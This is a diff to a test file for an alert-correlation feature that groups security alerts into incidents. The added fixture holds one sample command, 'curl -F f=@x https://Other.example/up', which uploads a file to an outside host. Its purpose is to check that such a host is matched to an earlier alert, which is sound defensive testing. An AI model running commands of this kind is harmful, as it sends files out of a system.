@@ -56,6 +56,10 @@ test('item 57: alerts become incidents by session, time window and shared indica
     await send(two, [ev({ event_id: 'i5', timestamp: now - 4 * MIN, session_id: 's9', payload: { rule_name: 'Upload to unknown host', destination: 'paste.example' } }), ev({ event_id: 'i6', timestamp: now - 4 * MIN, session_id: 's10', payload: { rule_name: 'Other', destination: 'other.example' } })]);
     items = await list(owner);
     assert.deepEqual(items.map((x) => x.alert_count).sort(), [1, 4]);
+    // an engine's upload alert names the host only inside the command
+    await send(two, [ev({ event_id: 'i8', timestamp: now - 4 * MIN, session_id: 's11', event_type: 'command_execution', payload: { command: 'curl -F f=@x https://Other.example/up; curl http://localhost:1/' } })]);
+    items = await list(owner);
+    assert.deepEqual(items.map((x) => x.alert_count).sort(), [2, 4]);
     // after a quiet period longer than the window, a new one
     await send(one, [ev({ event_id: 'i7', timestamp: now - 120 * MIN, payload: { rule_name: 'Early' } })]);
     assert.equal((await list(owner)).length, 3);
